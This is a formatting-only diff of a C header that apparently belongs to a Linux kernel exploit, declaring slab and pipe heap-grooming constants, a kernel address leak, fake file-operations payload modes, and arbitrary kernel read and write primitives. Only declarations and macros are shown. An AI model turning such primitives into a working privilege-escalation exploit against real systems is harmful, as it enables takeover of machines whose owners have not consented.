@@ -88,9 +88,9 @@
 #define KMALLOC_PIPE_INDEX 11
 #define KMALLOC_CACHE_TYPES 4
 #define KMALLOC_CACHE_SLOTS (KMALLOC_CACHE_TYPES * KMALLOC_BUCKETS)
-#define KMALLOC_CACHE_SLOT(type, index) \
+#define KMALLOC_CACHE_SLOT(type, index)                                                  \
   (KMALLOC_CACHES + ((type) * KMALLOC_BUCKETS + (index)) * 8)
-#define KMALLOC_CGROUP_PIPE_SLOT \
+#define KMALLOC_CGROUP_PIPE_SLOT                                                         \
   KMALLOC_CACHE_SLOT(KMALLOC_CGROUP_TYPE, KMALLOC_PIPE_INDEX)
 #define KMALLOC_PIPE_OBJ_SIZE 0x800
 
@@ -105,8 +105,7 @@
 #define PIPE_CPU_PARTIAL 2
 #define PIPE_DRAIN_SLABS 15
 #define PIPE_RECLAIM_SLABS 15
-#define PIPE_PARTIAL_GROUPS \
-  ((PIPE_MIN_PARTIAL + PIPE_CPU_PARTIAL - 1) / PIPE_CPU_PARTIAL)
+#define PIPE_PARTIAL_GROUPS ((PIPE_MIN_PARTIAL + PIPE_CPU_PARTIAL - 1) / PIPE_CPU_PARTIAL)
 #define PIPE_N_SLABS (PIPE_PARTIAL_GROUPS * PIPE_CPU_PARTIAL)
 #define PIPE_C_SLABS PIPE_CPU_PARTIAL
 #define PIPE_E_SLABS 2
@@ -118,9 +117,8 @@
 #define PIPE_MAX_ATTEMPTS 12
 
 #define P0_KERNEL_PHYS_DELTA (P0_KERNEL_PHYS_LOAD - P0_PHYS_OFFSET)
-#define P0_DATA_ALIAS_CONST(image_addr) \
-  (P0_PAGE_OFFSET | ((image_addr) - KIMAGE_TEXT_BASE + P0_KERNEL_PHYS_DELTA))
-
+#define P0_DATA_ALIAS_CONST(image_addr)                                                  \
+  (P0_PAGE_OFFSET | ((image_addr)-KIMAGE_TEXT_BASE + P0_KERNEL_PHYS_DELTA))
 
 #ifndef SLIDE_WAITER_WAKE_STATE
 #define SLIDE_WAITER_WAKE_STATE 3
@@ -130,11 +128,9 @@
 #endif
 #ifndef ROUTE_WAIT_SECONDS
 #endif
-#define SLIDE_NFULNL_LOGGER \
-  P0_DATA_ALIAS_CONST(SLIDE_NFULNL_LOGGER_IMAGE)
+#define SLIDE_NFULNL_LOGGER P0_DATA_ALIAS_CONST(SLIDE_NFULNL_LOGGER_IMAGE)
 #define SLIDE_LOGGERS_0_1 P0_DATA_ALIAS_CONST(SLIDE_LOGGERS_0_1_IMAGE)
-#define SLIDE_RANDOM_BOOT_ID_DATA \
-  P0_DATA_ALIAS_CONST(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE)
+#define SLIDE_RANDOM_BOOT_ID_DATA P0_DATA_ALIAS_CONST(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE)
 #ifndef SLIDE_WAITER_TREE_LEFT
 #define SLIDE_WAITER_TREE_LEFT SLIDE_RANDOM_BOOT_ID_DATA
 #endif
@@ -142,8 +138,7 @@
 #ifndef SLIDE_WAITER_TASK
 #define SLIDE_WAITER_TASK SLIDE_INIT_TASK
 #endif
-#define SLIDE_ROOT_TASK_GROUP \
-  P0_DATA_ALIAS_CONST(SLIDE_ROOT_TASK_GROUP_IMAGE)
+#define SLIDE_ROOT_TASK_GROUP P0_DATA_ALIAS_CONST(SLIDE_ROOT_TASK_GROUP_IMAGE)
 #define SLIDE_SYSCTL_BOOTID P0_DATA_ALIAS_CONST(SLIDE_SYSCTL_BOOTID_IMAGE)
 
 #define PAGE_PAYLOAD_FOPS 0
@@ -257,8 +252,7 @@ uintptr_t prepare_kernel_page(int payload_mode);
 uintptr_t prepare_good_kernel_page(int payload_mode);
 /* Optional hooks for tracing around the SKB reclaim window only. */
 typedef void (*page_reclaim_trace_fn)(void);
-void set_page_reclaim_trace_hooks(page_reclaim_trace_fn begin,
-                                  page_reclaim_trace_fn end);
+void set_page_reclaim_trace_hooks(page_reclaim_trace_fn begin, page_reclaim_trace_fn end);
 void page_reclaim_trace_begin(void);
 void page_reclaim_trace_end(void);
 extern int last_skb_reclaim_sent;
@@ -267,8 +261,7 @@ extern size_t last_skb_send_size;
 extern uintptr_t last_leaked_mm;
 
 void fdset_put_word(fd_set *set, int word, uint64_t value);
-void open_selected_fds(
-    fd_set *in, fd_set *out, fd_set *ex, int read_fd, int write_fd);
+void open_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd, int write_fd);
 void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex);
 void do_pselect_fake_lock_route(void);
 
@@ -277,13 +270,11 @@ int is_direct_ptr(uintptr_t value);
 
 int slide_leak_kernel_base(void);
 
-ssize_t configfs_write_once(
-    int fd, uintptr_t target, const void *data, size_t len);
+ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len);
 ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len);
 int is_direct_ptr(uintptr_t value);
 uint64_t kernel_read64(int fd, uintptr_t target);
-ssize_t kernel_write_data(
-    int fd, uintptr_t target, const void *data, size_t len);
+ssize_t kernel_write_data(int fd, uintptr_t target, const void *data, size_t len);
 ssize_t kernel_read_data(int fd, uintptr_t target, void *data, size_t len);
 int repair_fake_fops_llseek(int fd);
 int restore_slide_boot_id(int fd);
